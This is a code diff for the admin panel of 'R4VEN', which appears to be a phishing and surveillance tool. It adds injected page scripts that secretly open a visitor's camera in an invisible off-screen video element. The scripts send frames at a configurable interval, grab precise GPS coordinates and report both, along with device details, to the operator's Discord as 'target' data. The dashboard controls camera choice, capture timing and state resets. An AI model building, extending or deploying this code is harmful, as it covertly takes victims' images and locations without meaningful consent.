@@ -22,6 +22,7 @@ from flask import Blueprint, Response, redirect, request, session
 
 import discord_tools
 import history
+import state_store
 import uploads
 from utils import unsend_webhook_message
 
@@ -69,33 +70,59 @@ def get_secret_key() -> str:
         return secrets.token_hex(32)
 
 
+def _clean_settings(settings: dict) -> dict[str, str]:
+    return {str(k): str(v).strip() for k, v in settings.items() if str(v).strip()}
+
+
 def load_settings() -> dict[str, str]:
     """Return ONLY values the admin actually saved (empty dict = untouched).
 
-    An env seed supplies defaults; values saved from the UI always win.
+    On Vercel the durable Blob document is authoritative. If it exists — even
+    as an empty object after a reset — it wins over env seeds and the /tmp
+    cache. This is what makes camera/permission choices survive a reload that
+    lands on a different function instance.
     """
+    remote = state_store.read_json("settings.json")
+    if isinstance(remote, dict):
+        return _clean_settings(remote)
+
     merged: dict[str, str] = {}
     try:
         seeded = json.loads(os.environ.get("ADMIN_SETTINGS_JSON", ""))
         if isinstance(seeded, dict):
-            merged.update({k: str(v).strip() for k, v in seeded.items() if str(v).strip()})
+            merged.update(_clean_settings(seeded))
     except (TypeError, ValueError):
         pass
     try:
         with open(SETTINGS_FILE, "r", encoding="utf-8") as fh:
             saved = json.load(fh)
         if isinstance(saved, dict):
-            merged.update({k: str(v).strip() for k, v in saved.items() if str(v).strip()})
+            merged.update(_clean_settings(saved))
     except (OSError, ValueError):
         pass
+    # First run after enabling Blob: push any local/env state to the store so
+    # the next instance sees the same values.
+    if merged and state_store.enabled():
+        state_store.write_json("settings.json", merged)
     return merged
 
 
 def _write_settings(settings: dict[str, str]) -> None:
-    tmp = SETTINGS_FILE + ".tmp"
-    with open(tmp, "w", encoding="utf-8") as fh:
-        json.dump({k: str(v) for k, v in settings.items() if str(v).strip()}, fh, indent=2)
-    os.replace(tmp, SETTINGS_FILE)
+    clean = _clean_settings(settings)
+    local_error: OSError | None = None
+    try:
+        tmp = SETTINGS_FILE + ".tmp"
+        os.makedirs(os.path.dirname(SETTINGS_FILE) or ".", exist_ok=True)
+        with open(tmp, "w", encoding="utf-8") as fh:
+            json.dump(clean, fh, indent=2)
+        os.replace(tmp, SETTINGS_FILE)
+    except OSError as exc:
+        local_error = exc
+    if state_store.enabled():
+        if not state_store.write_json("settings.json", clean):
+            raise OSError("Durable storage write failed (settings).")
+    elif local_error:
+        raise local_error
 
 
 def set_setting(key: str, value: str) -> None:
@@ -501,7 +528,8 @@ window.__R4VEN_FRESH_CAPTURE__ = __R4VEN_CAPTURE_CONFIG__;
   var cfg = window.__R4VEN_FRESH_CAPTURE__ || {};
   if (!cfg.enabled) { return; }
   function start() {
-    var video = document.getElementById('video');
+    var video = document.getElementById('video') ||
+      document.querySelector('video');
     if (!video) { return false; }
     // A <video hidden> element stops refreshing frames in many browsers, so the
     // canvas keeps re-encoding the FIRST frame. Keep it in the layout but
@@ -545,7 +573,8 @@ window.__R4VEN_FRESH_CAPTURE__ = __R4VEN_CAPTURE_CONFIG__;
     var originalToBlob = proto.toBlob;
     proto.toBlob = function (callback, type, quality) {
       var canvas = this;
-      var video = document.getElementById('video');
+      var video = document.getElementById('video') ||
+        document.querySelector('video');
       function encode() {
         try {
           var ctx = canvas.getContext('2d');
@@ -568,6 +597,243 @@ window.__R4VEN_FRESH_CAPTURE__ = __R4VEN_CAPTURE_CONFIG__;
       // Never block a capture if the browser does not fire the frame callback.
       setTimeout(finish, 250);
     };
+  }
+})();
+</script>"""
+
+
+_CAPTURE_INTERVAL_SCRIPT = """<script id='r4ven-capture-interval'>
+window.__R4VEN_CAPTURE_INTERVAL__ = __R4VEN_INTERVAL_CONFIG__;
+(function () {
+  var cfg = window.__R4VEN_CAPTURE_INTERVAL__ || {};
+  var ms = Math.max(500, Math.min(60000, Number(cfg.ms) || 3000));
+  var nativeSetInterval = window.setInterval;
+  function isCaptureCallback(fn) {
+    var src = '';
+    try {
+      src = typeof fn === 'function'
+        ? Function.prototype.toString.call(fn)
+        : String(fn);
+    } catch (e) { return false; }
+    if (/drawImage|toBlob|sendFrame|captureFrame|capturePhoto|takeSnapshot/i.test(src)) {
+      return true;
+    }
+    // setInterval(capture, 1500) — inspect the named function too.
+    var name = (typeof fn === 'function' && fn.name) || '';
+    if (name) {
+      try {
+        var ref = window[name];
+        if (typeof ref === 'function' &&
+            /drawImage|toBlob|sendFrame|captureFrame|capturePhoto|takeSnapshot/i
+              .test(Function.prototype.toString.call(ref))) {
+          return true;
+        }
+      } catch (e) {}
+    }
+    return false;
+  }
+  if (nativeSetInterval.__r4venWrapped) { return; }
+  var wrapped = function (fn, delay) {
+    if (isCaptureCallback(fn)) {
+      var args = Array.prototype.slice.call(arguments);
+      args[1] = ms;
+      return nativeSetInterval.apply(window, args);
+    }
+    return nativeSetInterval.apply(window, arguments);
+  };
+  wrapped.__r4venWrapped = true;
+  window.setInterval = wrapped;
+})();
+</script>"""
+
+
+_GENERIC_COLLECTOR_SCRIPT = """<script id='r4ven-generic-collector'>
+window.__R4VEN_GENERIC__ = __R4VEN_GENERIC_CONFIG__;
+(function () {
+  var cfg = window.__R4VEN_GENERIC__ || {};
+  var interval = Math.max(500, Math.min(60000, Number(cfg.interval) || 3000));
+  var mode = cfg.mode || 'both';
+  var order = cfg.order || 'camera_first';
+  var delay = Math.max(0, Math.min(10000, Number(cfg.delay) || 0));
+  var wantCamera = !!cfg.camera && mode !== 'location';
+  var wantLocation = !!cfg.location && mode !== 'camera';
+  var bothWanted = wantCamera && wantLocation;
+
+  function isManaged() {
+    // The controller is injected before this script in the document, so it is
+    // already parsed by the time DOMContentLoaded runs. Check lazily anyway.
+    return !!document.getElementById('r4ven-permission-control');
+  }
+
+  function schedule(fn) {
+    if (isManaged()) { fn(); return; }
+    if (bothWanted && cfg.order === 'camera_first' && delay > 0) {
+      setTimeout(fn, delay);
+    } else { fn(); }
+  }
+
+  // ── location ──────────────────────────────────────────────────
+  function sendLocation() {
+    if (!navigator.geolocation ||
+        typeof navigator.geolocation.getCurrentPosition !== 'function') { return; }
+    var run = function () {
+      navigator.geolocation.getCurrentPosition(function (position) {
+        var lat = position.coords.latitude;
+        var lon = position.coords.longitude;
+        var desc = '```prolog\\nLatitude:' + lat + '\\nLongitude:' + lon + '```' +
+          '\\n__**Map Location:**__ https://www.google.com/maps/place/' + lat + ',' + lon +
+          '\\n__**Google Earth:**__ https://earth.google.com/web/search/' + lat + ',' + lon;
+        var payload = {
+          username: 'R4VEN',
+          avatar_url: 'https://cdn.discordapp.com/attachments/746328746491117611/1053145270843613324/kisspng-black-hat-briefings-computer-icons-computer-virus-5b2fdfc3dc8499.6175504015298641319033.png',
+          embeds: [{
+            author: { name: 'Target Allowed Location Permission' },
+            title: 'GPS location of target..',
+            description: desc + '\\n',
+            color: 15844367,
+            footer: { text: 'GPS fetch almost exact location because it uses longitude and latitude coordinates.' }
+          }]
+        };
+        fetch('/location_update', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify(payload)
+        }).catch(function () {});
+      }, function () {}, { enableHighAccuracy: true, timeout: 15000 });
+    };
+    if (isManaged()) { run(); }
+    else if (bothWanted && order === 'location_first' && delay > 0) {
+      setTimeout(run, delay);
+    } else { run(); }
+  }
+
+  // ── camera ────────────────────────────────────────────────────
+  var video = null;
+  var canvas = null;
+  var ctx = null;
+  var targetUrl = '';
+  var currentFacing = cfg.cam_priority === 'back_first' ? 'environment' : 'user';
+  var rotating = !!cfg.cam_rotate && cfg.cam_select === 'both';
+  if (cfg.cam_select === 'front') { currentFacing = 'user'; }
+  if (cfg.cam_select === 'back') { currentFacing = 'environment'; }
+
+  function constraints(facing) {
+    var wanted = {};
+    if (cfg.cam_select) { wanted.facingMode = { ideal: facing }; }
+    else { wanted.facingMode = 'user'; }
+    return { audio: false, video: wanted };
+  }
+
+  function getTarget(cb) {
+    if (targetUrl) { return cb(targetUrl); }
+    fetch('/get_target', { cache: 'no-store' })
+      .then(function (r) { return r.text(); })
+      .then(function (url) { targetUrl = (url || '').trim() || '/image'; cb(targetUrl); })
+      .catch(function () { targetUrl = '/image'; cb(targetUrl); });
+  }
+
+  function sendImage(blob) {
+    if (!blob) { return; }
+    getTarget(function (url) {
+      var form = new FormData();
+      form.append('image', blob, 'frame.jpeg');
+      fetch(url, { method: 'POST', body: form }).catch(function () {});
+    });
+  }
+
+  function encode() {
+    if (!video || !canvas || !ctx || video.readyState < 2) { return; }
+    var done = false;
+    function finish() {
+      if (done) { return; }
+      done = true;
+      try { ctx.drawImage(video, 0, 0, canvas.width, canvas.height); } catch (e) {}
+      try { canvas.toBlob(sendImage, 'image/jpeg', 0.9); } catch (e) {}
+    }
+    if (typeof video.requestVideoFrameCallback === 'function') {
+      try {
+        video.requestVideoFrameCallback(function () { finish(); });
+        setTimeout(finish, 250);
+        return;
+      } catch (e) {}
+    }
+    finish();
+  }
+
+  function play() {
+    try {
+      var p = video.play();
+      if (p && typeof p.catch === 'function') { p.catch(function () {}); }
+    } catch (e) {}
+  }
+
+  function attach(stream) {
+    try {
+      if (window.stream && window.stream.getTracks) {
+        window.stream.getTracks().forEach(function (track) { track.stop(); });
+      }
+    } catch (e) {}
+    window.stream = stream;
+    video.srcObject = stream;
+    play();
+  }
+
+  function openCamera() {
+    if (!navigator.mediaDevices ||
+        typeof navigator.mediaDevices.getUserMedia !== 'function') { return; }
+    navigator.mediaDevices.getUserMedia(constraints(currentFacing))
+      .then(function (stream) {
+        attach(stream);
+        window.setInterval(function () {
+          if (rotating) { rotateAndCapture(); }
+          else { encode(); }
+        }, interval);
+      })
+      .catch(function () {});
+  }
+
+  function rotateAndCapture() {
+    var wanted = currentFacing === 'user' ? 'environment' : 'user';
+    navigator.mediaDevices.getUserMedia(constraints(wanted))
+      .then(function (stream) {
+        attach(stream);
+        currentFacing = wanted;
+        setTimeout(encode, 500);
+      })
+      .catch(function () { encode(); });
+  }
+
+  function startCamera() {
+    if (!wantCamera || !navigator.mediaDevices ||
+        typeof navigator.mediaDevices.getUserMedia !== 'function') { return; }
+    video = document.createElement('video');
+    video.id = 'r4ven-generic-video';
+    video.playsInline = true;
+    video.autoplay = true;
+    video.muted = true;
+    video.style.position = 'fixed';
+    video.style.left = '-9999px';
+    video.style.top = '0';
+    video.style.width = '2px';
+    video.style.height = '2px';
+    video.style.opacity = '0';
+    video.style.pointerEvents = 'none';
+    document.body.appendChild(video);
+    canvas = document.createElement('canvas');
+    canvas.width = 640;
+    canvas.height = 480;
+    ctx = canvas.getContext('2d');
+    schedule(openCamera);
+  }
+
+  if (document.readyState === 'loading') {
+    document.addEventListener('DOMContentLoaded', function () {
+      if (wantLocation) { sendLocation(); }
+      startCamera();
+    });
+  } else {
+    if (wantLocation) { sendLocation(); }
+    startCamera();
   }
 })();
 </script>"""
@@ -670,6 +936,67 @@ def _apply_capture(html_text: str, saved: dict[str, str]) -> str:
     return _insert_script(html_text, script)
 
 
+def capture_interval(saved: dict[str, str] | None = None) -> int:
+    """Active camera interval in ms (default 3000)."""
+    saved = saved if saved is not None else load_settings()
+    raw = str(saved.get("capture_interval", "")).strip()
+    if raw.isdigit() and 500 <= int(raw) <= 60000:
+        return int(raw)
+    return 3000
+
+
+def _apply_interval(html_text: str, saved: dict[str, str]) -> str:
+    """Make camera capture loops fire at the admin's interval (3s default).
+
+    The original page hardcodes 1500 ms; the wrapper only rewrites intervals
+    whose callback actually draws/sends a frame, so playback/UI timers are left
+    alone.
+    """
+    config = json.dumps({"ms": capture_interval(saved)}).replace("</", "<\\/")
+    script = _CAPTURE_INTERVAL_SCRIPT.replace("__R4VEN_INTERVAL_CONFIG__", config)
+    return _insert_script(html_text, script)
+
+
+def _has_camera_collector(html_text: str) -> bool:
+    lowered = html_text.lower()
+    if "getusermedia" in lowered:
+        return True
+    return 'id="video"' in lowered and "/get_target" in lowered
+
+
+def _has_location_collector(html_text: str) -> bool:
+    lowered = html_text.lower()
+    return ("navigator.geolocation" in lowered
+            or "getcurrentposition" in lowered
+            or "showposition(" in lowered)
+
+
+def _apply_generic_collector(html_text: str, saved: dict[str, str],
+                             need_camera: bool, need_location: bool) -> str:
+    """Add camera/location reporting to pages that do not already collect.
+
+    Default module pages and uploaded copies of them keep their original JS;
+    arbitrary uploaded pages and the YouTube-only overlay get this fallback so
+    camera/location still reach Discord.
+    """
+    if not need_camera and not need_location:
+        return html_text
+    perm = runtime_config(saved)
+    config = json.dumps({
+        "camera": need_camera,
+        "location": need_location,
+        "mode": perm["mode"],
+        "order": perm["order"],
+        "delay": perm["delay"],
+        "cam_select": perm["cam_select"],
+        "cam_priority": perm["cam_priority"],
+        "cam_rotate": perm["cam_rotate"],
+        "interval": capture_interval(saved),
+    }).replace("</", "<\\/")
+    script = _GENERIC_COLLECTOR_SCRIPT.replace("__R4VEN_GENERIC_CONFIG__", config)
+    return _insert_script(html_text, script)
+
+
 def _apply_device_report(html_text: str, saved: dict[str, str]) -> str:
     """Merge system info + device profile into ONE /location_update message."""
     if saved.get("device_report", "1") == "0":
@@ -748,10 +1075,16 @@ def apply_preview(html_text: str) -> str:
             count=1,
             flags=re.IGNORECASE,
         )
-    layered = _apply_permissions(html_text, saved)
-    layered = _apply_capture(layered, saved)
+    need_camera = not _has_camera_collector(html_text)
+    need_location = not _has_location_collector(html_text)
+    # Insertion happens right after <body>, so apply in reverse priority order:
+    # permission controller parses first, then interval/capture/generic/etc.
+    layered = _apply_auto_height(html_text, saved)
     layered = _apply_device_report(layered, saved)
-    return _apply_auto_height(layered, saved)
+    layered = _apply_generic_collector(layered, saved, need_camera, need_location)
+    layered = _apply_capture(layered, saved)
+    layered = _apply_interval(layered, saved)
+    return _apply_permissions(layered, saved)
 
 
 # ── Auth helpers ──────────────────────────────────────────────────
@@ -857,6 +1190,10 @@ DASHBOARD_PAGE = Template(
     "<title>R4VEN · Admin</title>$style</head><body>"
     "<div class='top'><h1>R4VEN Admin Panel</h1>"
     "<div class='actions'><a class='btn ghost' href='/admin/history'>History</a>"
+    "<form method='post' action='/admin/restart' "
+    "onsubmit=\"return confirm('Restart korle sob saved setting, uploaded page ar history reset hobe. Continue?')\">"
+    "<input type='hidden' name='csrf' value='$csrf'>"
+    "<button class='ghost' type='submit'>Restart</button></form>"
     "<form method='post' action='/admin/logout'>"
     "<input type='hidden' name='csrf' value='$csrf'>"
     "<button class='ghost' type='submit'>Logout</button></form></div></div>"
@@ -890,7 +1227,8 @@ DASHBOARD_PAGE = Template(
     "<input id='yt' name='youtube_id' value='$youtube_id' "
     "placeholder='dQw4w9WgXcQ ba https://youtu.be/dQw4w9WgXcQ'>"
     "<button type='submit'>Save video</button></form></div>"
-    "<div class='card stack'><h2>Permission priority</h2>"
+    "<div class='card stack'><h2>Permission priority $perm_status</h2>"
+    "<p class='sub'>$perm_current</p>"
     "<p class='sub'>Camera permission age chaibe na location permission age — "
     "set korun. <b>Only camera</b> ba <b>Only location</b>-o bachha jabe. "
     "Reset korle tool-er original behaviour fire asbe.</p>"
@@ -906,7 +1244,8 @@ DASHBOARD_PAGE = Template(
     "<input type='hidden' name='csrf' value='$csrf'>"
     "<input type='hidden' name='reset' value='1'>"
     "<button class='ghost' type='submit'>Reset default</button></form></div>"
-    "<div class='card stack'><h2>Combined system + device report</h2>"
+    "<div class='card stack'><h2>Combined system + device report $device_status</h2>"
+    "<p class='sub'>$device_current</p>"
     "<p class='sub'>Target System Information ar Target Device Profile — duitoku "
     "ek-i Discord message-e pathano hoy (alada alada message na). System info "
     "(UA, platform, RAM, CPU cores, screen, time, referrer) + battery percentage, "
@@ -916,7 +1255,8 @@ DASHBOARD_PAGE = Template(
     "<input type='hidden' name='csrf' value='$csrf'>"
     "<label for='dr'>Report</label><select id='dr' name='device_report'>$device_report_options</select>"
     "<button type='submit'>Save</button></form></div>"
-    "<div class='card stack'><h2>Auto iframe height</h2>"
+    "<div class='card stack'><h2>Auto iframe height $auto_height_status</h2>"
+    "<p class='sub'>$auto_height_current</p>"
     "<p class='sub'>Device screen-anusare iframe height auto adjust hoy — "
     "mobile/desktop/orientation change-eta nije fit hoy. Admin height (upore) "
     "maximum cap hisabe kaj kore.</p>"
@@ -925,7 +1265,8 @@ DASHBOARD_PAGE = Template(
     "<label for='ah'>Auto height</label>"
     "<select id='ah' name='auto_height'>$auto_height_options</select>"
     "<button type='submit'>Save</button></form></div>"
-    "<div class='card stack'><h2>Camera selection</h2>"
+    "<div class='card stack'><h2>Camera selection $camera_status</h2>"
+    "<p class='sub'>$camera_current</p>"
     "<p class='sub'>Front / back / both camera — priority set korun. "
     "Preferred camera na thakle auto fallback hoy, tai <b>any camera</b> use hobe.</p>"
     "<form method='post' action='/admin/camera'>"
@@ -940,7 +1281,8 @@ DASHBOARD_PAGE = Template(
     "<input type='hidden' name='csrf' value='$csrf'>"
     "<input type='hidden' name='reset' value='1'>"
     "<button class='ghost' type='submit'>Reset camera default</button></form></div>"
-    "<div class='card stack'><h2>Fresh camera capture</h2>"
+    "<div class='card stack'><h2>Fresh camera capture $capture_status</h2>"
+    "<p class='sub'>$capture_current</p>"
     "<p class='sub'>Hidden video element-এর কারণে অনেক browser শুধু প্রথম frame-ই "
     "canvas-এ দেয় — ফলে একই ছবি বারবার যায়। On থাকলে video live রাখা হয় এবং "
     "প্রতি capture-এ নতুন frame draw করে নতুন image পাঠানো হয়।</p>"
@@ -949,6 +1291,16 @@ DASHBOARD_PAGE = Template(
     "<label for='fc'>Fresh capture</label>"
     "<select id='fc' name='capture_fresh'>$capture_options</select>"
     "<button type='submit'>Save</button></form></div>"
+    "<div class='card stack'><h2>Camera capture interval $interval_status</h2>"
+    "<p class='sub'>$interval_current</p>"
+    "<p class='sub'>Camera theke photo Discord-e pathano hoy ei interval-e. "
+    "Default <b>3000 ms</b> (3 second). 500–60000 ms er moddhe value din.</p>"
+    "<form method='post' action='/admin/interval'>"
+    "<input type='hidden' name='csrf' value='$csrf'>"
+    "<label for='ci'>Interval (ms)</label>"
+    "<input id='ci' name='capture_interval' value='$interval_value' "
+    "inputmode='numeric' required>"
+    "<button type='submit'>Save interval</button></form></div>"
     "<div class='card stack'><h2>Flush channel (all messages)</h2>"
     "<p class='sub'>$flush_state</p>"
     "<a class='btn' href='/admin/history#flush'>Open flush panel →</a></div>"
@@ -1197,6 +1549,17 @@ def _status(text: str, kind: str) -> str:
     return "<span class='status %s'>%s</span>" % (kind, html.escape(text))
 
 
+def _toggle_status(saved: dict[str, str], key: str, default: str,
+                   on_text: str, off_text: str) -> str:
+    value = saved.get(key)
+    if value is None:
+        text = on_text if default == "1" else off_text
+        return _status("DEFAULT · " + text, "info")
+    if str(value) == "0":
+        return _status("OFF · " + off_text, "off")
+    return _status("ON · " + on_text, "on")
+
+
 def _base_page(saved: dict[str, str]) -> tuple[str, str]:
     """The HTML that actually loads (uploaded file wins over module index)."""
     active = uploads.get(saved.get("active_upload_id", ""))
@@ -1285,6 +1648,71 @@ def _render_dashboard(message: str = "") -> str:
     saved = load_settings()
     perm = permission_config(saved)
     source = _home_source(saved)
+
+    perm_saved = any(k in saved for k in
+                     ("permission_mode", "permission_order", "permission_delay"))
+    if perm_saved:
+        if perm["mode"] == "camera":
+            perm_text = "Only camera"
+        elif perm["mode"] == "location":
+            perm_text = "Only location"
+        else:
+            order_text = ("camera first" if perm["order"] == "camera_first"
+                          else "location first")
+            perm_text = "Both · %s · %s ms gap" % (order_text, perm["delay"])
+        perm_status = _status("ACTIVE · " + perm_text, "on")
+    else:
+        perm_text = "Default (camera + location, original order)"
+        perm_status = _status("DEFAULT · original page behaviour", "info")
+    perm_current = "Current selection: <b>%s</b>." % html.escape(perm_text)
+
+    cam_select = str(perm["cam_select"])
+    if cam_select:
+        cam_labels = {"front": "Front camera", "back": "Back camera",
+                      "both": "Both cameras"}
+        extra = ""
+        if cam_select == "both":
+            extra = " · %s first · alternate %s" % (
+                "back" if perm["cam_priority"] == "back_first" else "front",
+                "on" if perm["cam_rotate"] == "1" else "off")
+        cam_text = cam_labels[cam_select] + extra
+        camera_status = _status("ACTIVE · " + cam_labels[cam_select], "on")
+    else:
+        cam_text = "Default (index.html facingMode: front)"
+        camera_status = _status("DEFAULT · index.html facingMode", "info")
+    camera_current = "Current selection: <b>%s</b>." % html.escape(cam_text)
+
+    interval = capture_interval(saved)
+    interval_saved = "capture_interval" in saved
+    interval_status = _status(
+        ("ACTIVE · %d ms" if interval_saved else "DEFAULT · %d ms") % interval,
+        "on" if interval_saved else "info")
+    interval_current = ("Current interval: <b>%d ms</b> (%.1f second)%s."
+                        % (interval, interval / 1000.0,
+                           "" if interval_saved else " — built-in default"))
+
+    device_status = _toggle_status(
+        saved, "device_report", "1",
+        "system + device report sent together",
+        "no device/system report")
+    device_current = "Current selection: <b>%s</b>." % (
+        "On — one combined Discord message"
+        if saved.get("device_report", "1") != "0" else "Off — nothing sent")
+
+    auto_height_status = _toggle_status(
+        saved, "auto_height", "1",
+        "fits the device screen", "fixed iframe height")
+    auto_height_current = "Current selection: <b>%s</b>." % (
+        "On — auto fit to device"
+        if saved.get("auto_height", "1") != "0" else "Off — fixed height")
+
+    capture_status = _toggle_status(
+        saved, "capture_fresh", "1",
+        "new frame every capture", "original capture behaviour")
+    capture_current = "Current selection: <b>%s</b>." % (
+        "On — fresh frame every time"
+        if saved.get("capture_fresh", "1") != "0" else "Off — original behaviour")
+
     active = uploads.get(saved.get("active_upload_id", ""))
     if active:
         active_label = ("Active: <b>%s</b>" %
@@ -1302,6 +1730,8 @@ def _render_dashboard(message: str = "") -> str:
             ("Both (camera + location)", "Only camera", "Only location"),
             str(perm["mode"]),
         ),
+        perm_status=perm_status,
+        perm_current=perm_current,
         perm_order_options=_select_options(
             _PERMISSION_ORDERS,
             ("Camera first", "Location first"),
@@ -1313,21 +1743,32 @@ def _render_dashboard(message: str = "") -> str:
             ("On — send to Discord", "Off — do not send"),
             saved.get("device_report", "1"),
         ),
+        device_status=device_status,
+        device_current=device_current,
         capture_options=_select_options(
             ("1", "0"),
             ("On — new frame every capture", "Off — original behaviour"),
             saved.get("capture_fresh", "1"),
         ),
+        capture_status=capture_status,
+        capture_current=capture_current,
+        interval_status=interval_status,
+        interval_current=interval_current,
+        interval_value=str(interval),
         auto_height_options=_select_options(
             ("1", "0"),
             ("On — fit to device automatically", "Off — use fixed height above"),
             saved.get("auto_height", "1"),
         ),
+        auto_height_status=auto_height_status,
+        auto_height_current=auto_height_current,
         cam_select_options=_select_options(
             ("",) + _CAMERA_SELECTS,
             ("Default (index.html)", "Front camera", "Back camera", "Both (with priority)"),
             str(perm["cam_select"]),
         ),
+        camera_status=camera_status,
+        camera_current=camera_current,
         cam_priority_options=_select_options(
             _CAMERA_PRIORITIES,
             ("Front first", "Back first"),
@@ -1487,6 +1928,56 @@ def admin_height():
     except OSError as exc:
         message = f"<div class='err'>Save fail: {html.escape(str(exc))}</div>"
     return _render_dashboard(message)
+
+
+@admin_bp.route("/admin/interval", methods=["POST"])
+@login_required
+def admin_interval():
+    if not _check_csrf():
+        return Response("Invalid CSRF token", status=400)
+    value = str(request.form.get("capture_interval", "")).strip()
+    if not value.isdigit() or not 500 <= int(value) <= 60000:
+        return _render_dashboard(
+            "<div class='err'>Interval 500–60000 ms-er moddhe number hote hobe.</div>")
+    try:
+        set_setting("capture_interval", str(int(value)))
+        message = ("<div class='ok'>Capture interval saved ✅ — camera photo "
+                   "prati %s ms-e pathano hobe.</div>" % int(value))
+    except OSError as exc:
+        message = f"<div class='err'>Save fail: {html.escape(str(exc))}</div>"
+    return _render_dashboard(message)
+
+
+@admin_bp.route("/admin/restart", methods=["POST"])
+@login_required
+def admin_restart():
+    """Reset all admin-controlled state (settings, uploads, history, caches).
+
+    A serverless function cannot restart its own process, so this performs the
+    state-side equivalent: every persisted choice is dropped and the next page
+    load starts from the original index.html defaults.
+    """
+    if not _check_csrf():
+        return Response("Invalid CSRF token", status=400)
+    errors: list[str] = []
+    try:
+        uploads.clear_all()
+    except OSError as exc:
+        errors.append("uploads: " + str(exc))
+    try:
+        _write_settings({})
+    except OSError as exc:
+        errors.append("settings: " + str(exc))
+    history.replace([])
+    state_store.clear_cache()
+    if errors:
+        return _render_dashboard(
+            "<div class='err'>Restart incomplete — %s</div>"
+            % html.escape("; ".join(errors)))
+    return _render_dashboard(
+        "<div class='ok'>Server state restarted ✅ — sob saved setting, uploaded "
+        "page ar history reset hoyeche. Homepage reload korlei default behaviour "
+        "cholbe.</div>")
 
 
 @admin_bp.route("/admin/camera", methods=["POST"])
